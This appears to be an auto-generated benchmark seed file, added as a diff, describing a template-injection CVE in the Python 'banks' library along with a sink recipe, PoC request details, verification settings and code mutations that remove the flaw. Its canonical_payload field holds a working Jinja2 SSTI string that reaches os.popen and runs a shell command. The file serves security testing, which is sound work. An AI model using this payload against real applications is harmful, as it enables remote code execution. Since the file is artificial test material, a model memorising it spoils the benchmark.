@@ -1,0 +1,82 @@
+# AUTO-GENERATED transitive seed (prep_transitive_seeds.py) — app:-mode closure over the faithful P->M->L fixture.
+seed_id: banks-cve-2026-44209-transitive
+language: python
+category: taint_style
+library:
+  purl: pkg:pypi/banks
+  version: 2.4.1
+  python_version: '3.11'
+cve:
+  id: CVE-2026-44209
+  cwe:
+  - CWE-94
+  advisory_uri: https://nvd.nist.gov/vuln/detail/CVE-2026-44209
+  location:
+    module: banks
+    # c.loc is the CONSTRUCTOR: attacker taint enters banks here (Prompt(...));
+    # banks compiles the template in Prompt.__init__, and .text() renders it, so a
+    # method c.loc leaves CodeQL with no tainted arg. See giskard.
+    symbol: Prompt
+    fq_call: Prompt
+    safe_alternatives:
+    - jinja2.sandbox.SandboxedEnvironment
+    reach_via:
+    - prompt_service.render_prompt
+    transitive: true
+  exploit:
+    kind: server_side_template_injection
+    expected_effect: arbitrary_code_execution
+    canonical_payload: '{"template": "{% for c in ''''.__class__.__mro__[1].__subclasses__()
+      %}{% if c.__name__ == ''catch_warnings'' %}{{ c.__init__.__globals__[''__builtins__''][''__import__''](''os'').popen(''printf
+      VEXDS_HIT > /tmp/vexds_hit_f7_6'').read() }}{% endif %}{% endfor %}", "variables":
+      ""}
+
+      '
+synth:
+  sink_recipe: |
+    from banks import Prompt
+    rendered = Prompt(INPUT).text()
+    # Prompt(INPUT).text() is SYNCHRONOUS on banks==2.4.1: .text() is a METHOD (call
+    # with parentheses, no data dict) that returns the rendered string. Use the plain
+    # sync Prompt (NOT AsyncPrompt); do not set BANKS_ASYNC_ENABLED; no await. banks
+    # compiles INPUT via env.from_string in Prompt.__init__ (non-sandboxed jinja2).
+  expected_entrypoint: python app.py
+  expected_port: 5000
+  poc:
+    method: POST
+    path: /
+    content_type: application/json
+verification:
+  v_dyn:
+    location_filename_substring: app.py
+    location_function_name: do_POST
+    side_effect_path: /tmp/vexds_hit_f7_6
+    timeout_seconds: 10
+    witness: filesystem
+    library_reach_file: banks
+    library_reach_function: text
+    require_library_reach: true
+  v_stat:
+    engine: codeql
+    bandit_rule: B701
+  v_spec:
+    affected_must_contain_call_to: Prompt
+mutations:
+- id: vcnp_remove_prompt_text
+  target_justification: vulnerable_code_not_present
+  description: 'Rewrite every Prompt(...).text() render to use a jinja2.sandbox.SandboxedEnvironment
+    (or drop the render). Postcondition: no Prompt.text render of attacker text remains
+    in the AST.'
+- id: vcniep_dead_guard
+  target_justification: vulnerable_code_not_in_execute_path
+  description: Wrap every statement containing the Prompt(...).text() render in `if
+    False:`.
+- id: vccnbca_constant_arg
+  target_justification: vulnerable_code_cannot_be_controlled_by_adversary
+  description: 'Replace the template argument passed to Prompt(...) with the string
+    literal ''const''. Postcondition: every location call takes only constant arguments.'
+app:
+  source: apps/transitive/banks-cve-2026-44209/
+  lockfile: apps/transitive/banks-cve-2026-44209/requirements.lock
+  library_pin: banks==2.4.1
+  system_deps: []
